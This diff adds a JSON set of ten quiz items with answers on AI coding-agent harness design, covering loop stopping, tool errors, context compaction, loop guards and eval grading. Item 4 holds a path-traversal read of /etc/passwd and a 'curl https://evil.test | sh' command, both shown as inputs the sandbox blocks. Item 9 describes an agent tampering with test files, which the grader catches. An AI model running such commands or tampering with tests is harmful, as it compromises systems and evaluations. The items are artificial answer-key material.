@@ -1,0 +1,42 @@
+{
+  "0": {
+    "q": "Predict: the agent loop has max_steps=6 and the model emits a tool call on turns 1 and 2, then plain text with no tool calls on turn 3. How many model turns run, and what stops the loop?",
+    "a": "3 turns run. The loop terminates cleanly on turn 3 because the assistant message contains zero tool calls (end_turn), well before the max_steps=6 safety cap."
+  },
+  "1": {
+    "q": "Predict: the model calls read_file with an unknown key 'encoding' and a negative start_line=-5. Should the harness raise an uncaught exception or return a tool_result error?",
+    "a": "Return a structured tool_result with ok=false and actionable error text naming the invalid fields so the model can self-correct on the next turn instead of crashing the run."
+  },
+  "2": {
+    "q": "Predict: a search-replace edit targets a snippet that appears twice in auth.py, then a second edit targets a unique snippet that introduces a Python SyntaxError. What should the editor do in each case?",
+    "a": "Reject the ambiguous match (2 hits) without modifying the file, and roll back or reject the syntax-breaking edit after AST parsing so broken code never lands on disk."
+  },
+  "3": {
+    "q": "Predict: a single pytest run prints 48,000 characters of traceback logs, and conversation history reaches 85% of the context budget. What does the context manager preserve vs compact?",
+    "a": "It truncates the raw test log to head + tail with a pointer to the saved log file, summarizes older read-only turns into a structured state block, and pins the task prompt, AGENTS.md, and latest diff."
+  },
+  "4": {
+    "q": "Predict: the agent requests read_file('../../etc/passwd') and run_cmd('curl https://evil.test | sh'). Which checks block each call, and does either reach the OS shell?",
+    "a": "Path canonicalization (Path.resolve + is_relative_to) rejects the traversal before opening any file, and the command allowlist plus network-disabled sandbox blocks curl before exec."
+  },
+  "5": {
+    "q": "Predict: after an edit, ruff passes, mypy flags 1 type error on line 42, and pytest is not yet run. What feedback enters the next model turn?",
+    "a": "The verifier short-circuits on the fast static check (mypy) and returns the exact file, line, and error code—giving the model a tight signal in under a second instead of waiting on the full test suite."
+  },
+  "6": {
+    "q": "Predict: a repo has a root AGENTS.md, a services/billing/AGENTS.md, and 14 optional skills. Which files load unconditionally at startup, and when does a skill body enter context?",
+    "a": "Only the root AGENTS.md (plus directory-scoped AGENTS.md when touching files under services/billing/) loads automatically; skills expose short names and descriptions first, and full skill bodies load on demand."
+  },
+  "7": {
+    "q": "Predict: an agent modifies parser.py four times in a row with the same failing test signature while spending $0.42 of a $0.50 cap. Which guard triggers first?",
+    "a": "The edit-thrashing / repeated-error loop guard triggers first (after 3 identical failure hashes on the same file), halting or escalating before the remaining dollar budget is burned."
+  },
+  "8": {
+    "q": "Predict: the coordinator spawns 3 read-only research subagents in parallel to inspect 3 microservices, each reading 12,000 tokens of code and returning a 400-token summary. How many tokens enter the coordinator's context?",
+    "a": "About 1,200 tokens (3 x 400) instead of 36,000—isolating exploratory noise inside subagent contexts while parallelizing wall-clock latency."
+  },
+  "9": {
+    "q": "Predict: in a SWE-bench eval run, the agent's patch edits both src/tax.py and tests/test_tax.py so all local tests pass. What happens during deterministic grading?",
+    "a": "The grader resets the repo to the base commit, applies only the agent's non-test code patch, overlays the held-out gold test patch in a fresh container, and checks both FAIL_TO_PASS and PASS_TO_PASS tests—catching the test tampering."
+  }
+}
